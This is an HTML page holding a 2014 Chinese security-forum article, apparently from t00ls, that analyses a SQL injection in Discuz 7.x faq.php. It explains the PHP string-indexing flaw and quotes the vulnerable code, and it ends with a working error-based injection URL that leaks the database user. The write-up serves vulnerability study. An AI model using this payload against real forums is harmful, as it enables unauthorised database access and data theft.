@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Discuz7.x faq.php 注入漏洞分析 取值不当造成的安全隐患</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Discuz7.x faq.php 注入漏洞分析 取值不当造成的安全隐患</h1>
+
+<div class="meta">
+
+作者：Rices
+
+<br>
+
+发布时间：2014-07-02 18:48:11
+
+<br>
+
+浏览：12123
+
+&nbsp;&nbsp;
+
+评论：95
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Discuz7.x faq.php 注入漏洞分析 取值不当造成的安全隐患</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-07-02 18:48:11</span>
+<span class="meta_comments"><a href="articles-27175.html#comments">95</a></span>
+                        <span class="meta_author"><a href="members-profile-5336.html" title="Rices" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Rices</a></span>
+                        <span class="meta_eyes">12123</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+刚回家就看到到处都在讨论这个漏洞, 闲的蛋疼就去看了下怎么形成的. 结果不看不知道, 一看就吓我一跳<br>
+没有想到在php里面, 如果取值不严谨的话还会有这样一种BUG的情况发生, 其实说来这也不算什么BUG, 只是一个机制问题<br>
+在分析前先给大家看一个例子, 在GPC开启的状态下假如有这样一段代码:<div id="code0"><pre><code class="php">&lt;?php<br>
+$sql = $_GET['sql'];<br>
+echo $sql;<br>
+exit;<br>
+?&gt;</code></pre></div>我们执行下会发现输出如下内容:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407021903d77bd3657848e9ec.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407021903d77bd3657848e9ec.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+没有任何问题, 传递过去的单引号被用反斜杠转义了. 但是, 如果是这样写的呢?<div id="code1"><pre><code class="php">&lt;?php<br>
+$sql = $_GET['sql'];<br>
+echo $sql[0];<br>
+exit;<br>
+?&gt;</code></pre></div>我们在来输出下看看~<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407021903018c9dbea410032b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407021903018c9dbea410032b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+可以看到这个时候我们传递过来的单引号没有了, 反而剩下了一个反斜杠, 到这里算是一取值的小BUG吧<br>
+简单的理解的话, 如果你的值为String而非Array的情况下, 在php里若用php的数组取值方式$XX[0], 那么转移过的 \' 将变成 \<br>
+也就是说这个时候php会将你的string来进行一个拆解处理 <br>
+假设$sql=123456 那么$sql[0]就会取出字符串1 $sql[1]就会取出字符串2<br>
+而$sql =\' 的话那么自然$sql[0] 就只获取了 \ 反斜杠一个字符串<br>
+<br>
+那么再来看Discuz7.2的漏洞代码: (faq.php文件grouppermission)<div id="code2"><pre><code class="php">} elseif($action == 'grouppermission') {<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; require_once './include/forum.func.php';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; require_once language('misc');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $permlang = $language;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; unset($language);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $searchgroupid = isset($searchgroupid) ? intval($searchgroupid) : $groupid;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $groups = $grouplist = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $query = $db-&gt;query("SELECT groupid, type, grouptitle, radminid FROM {$tablepre}usergroups ORDER BY (creditshigher&lt;&gt;'0' || creditslower&lt;&gt;'0'), creditslower");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cgdata = $nextgid = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while($group = $db-&gt;fetch_array($query)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $group['type'] = $group['type'] == 'special' &amp;&amp; $group['radminid'] ? 'specialadmin' : $group['type'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $groups[$group['type']][] = array($group['groupid'], $group['grouptitle']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $grouplist[$group['type']] .= '&lt;option value="'.$group['groupid'].'"'.($searchgroupid == $group['groupid'] ? ' selected="selected"' : '').'&gt;'.$group['grouptitle'].($groupid == $group['groupid'] ? ' &amp;larr;' : '').'&lt;/option&gt;';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($group['groupid'] == $searchgroupid) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cgdata = array($group['type'], count($groups[$group['type']]) - 1, $group['groupid']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($cgdata[0] == 'member') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $nextgid = $groups[$cgdata[0]][$cgdata[1] + 1][0];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($cgdata[1] &gt; 0) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $gids[1] = $groups[$cgdata[0]][$cgdata[1] - 1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $gids[2] = $groups[$cgdata[0]][$cgdata[1]];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($cgdata[1] &lt; count($groups[$cgdata[0]]) - 1) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $gids[3] = $groups[$cgdata[0]][$cgdata[1] + 1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(count($gids) == 2) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $gids[4] = $groups[$cgdata[0]][$cgdata[1] + 2];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } elseif(count($gids) == 2) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $gids[0] = $groups[$cgdata[0]][$cgdata[1] - 2];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $gids[1] = $groups[$cgdata[0]][$cgdata[1]];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ksort($gids);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $groupids = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach($gids as $row) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $groupids[] = $row[0]; //问题就出在这里<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $query = $db-&gt;query("SELECT * FROM {$tablepre}usergroups u LEFT JOIN {$tablepre}admingroups a ON u.groupid=a.admingid WHERE u.groupid IN (".implodeids($groupids).")"); //直接带入<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $groups = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while($group = $db-&gt;fetch_array($query)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $group['maxattachsize'] = $group['maxattachsize'] / 1024;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $group['maxsizeperday'] = $group['maxsizeperday'] / 1024;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $group['maxbiosize'] = $group['maxbiosize'] ? $group['maxbiosize'] : 200;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($searchgroupid == $group['groupid']) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $currenti = $group['groupid'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $groups[$group['groupid']] = $group;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }</code></pre></div>$groupids是从$gids赋值过去的, 而这里Discuz并没有初始化$gids, 而是直接以数组的方式来给$gids赋值<br>
+所以$gids的的值我们可以通过数组的方式传递进入程序, 所以这里$gids是可控的~<br>
+我们随便传一点东西过去~ 来print_r一下$gids的值:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140702190314370e41cf68192e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140702190314370e41cf68192e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后下面有一段foreach<div id="code3"><pre><code>foreach($gids as $row) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $groupids[] = $row[0]; //问题就出在这里<br>
+}</code></pre></div>这里Discuz只考虑到了自己程序的取值, 因为$gids原始形成的就是一个多维数组, 但是既然我们可控的话, 漏洞在这里就产生了<br>
+看我们最开始说的, 这种取值方法如果目标非Array的话, 那么单引号就没有了~ 我们来测试下<br>
+传递 1.php?gids[t00ls]=%27<br>
+然后我们直接print_r处理后的$groupids~<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407021903c7ae6f12cd6c2ef3.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407021903c7ae6f12cd6c2ef3.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+可以看到单引号已经不见了, 只剩下了一个反斜杠, 那么再结合Discuz的implodeids函数一处理~ 漏洞就产生了~<br>
+我们直接让程序执行下去看看是什么结果<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407021903ff89f1bcbd1cc09b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407021903ff89f1bcbd1cc09b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+最后EXP:<br>
+<div class="quote"><blockquote>faq.php?action=grouppermission&amp;gids[t00ls]=%27&amp;gids[t00ls1][]=,(select 1 from(select count(*),concat((select (select concat(user(),0x7e,0x5430304C5320474F21,0x7e))),floor(rand(0)*2))x from information_schema.tables group by x)a))%23</blockquote></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407021903b5095a2f45516067.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407021903b5095a2f45516067.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/53/36_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5336.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Rices</span></a><span class="posts">154篇文章</span><span class="posts">2133篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
